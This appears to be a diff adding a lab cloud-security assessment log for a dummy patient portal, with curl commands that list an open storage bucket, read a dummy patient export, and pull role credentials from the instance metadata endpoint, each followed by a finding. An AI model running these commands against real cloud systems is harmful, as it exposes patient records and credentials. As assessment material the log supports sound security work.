@@ -1,0 +1,18 @@
+$ curl -s http://<cloud-stand-in>/
+<h1>SentryCare Cloud Patient Portal (lab)</h1>
+
+$ curl -s http://<cloud-stand-in>/bucket/        # unauthenticated bucket listing
+<ListBucketResult><Key>patients_export_2026.csv</Key><Key>db_backup_2026-12-01.sql.gz</Key><Key>staff_roster.xlsx</Key></ListBucketResult>
+FINDING: Public, unauthenticated object listing (misconfigured storage bucket) -- CSPM-class finding.
+
+$ curl -s http://<cloud-stand-in>/bucket/patients_export_2026.csv
+id,name
+101,Dummy Patient A
+102,Dummy Patient B
+FINDING: The listed objects are themselves readable without authentication -- dummy patient data exposed.
+
+$ curl -s http://<cloud-stand-in>/latest/meta-data/iam/security-credentials/
+sentrycare-app-role
+$ curl -s http://<cloud-stand-in>/latest/meta-data/iam/security-credentials/sentrycare-app-role
+{"AccessKeyId": "DUMMY-LAB-KEY", "SecretAccessKey": "dummy-lab-secret", "Token": "dummy"}
+FINDING: Cloud instance metadata service reachable and returning role credentials without any SSRF protection (IMDSv1-style exposure) -- CSPM-class finding.
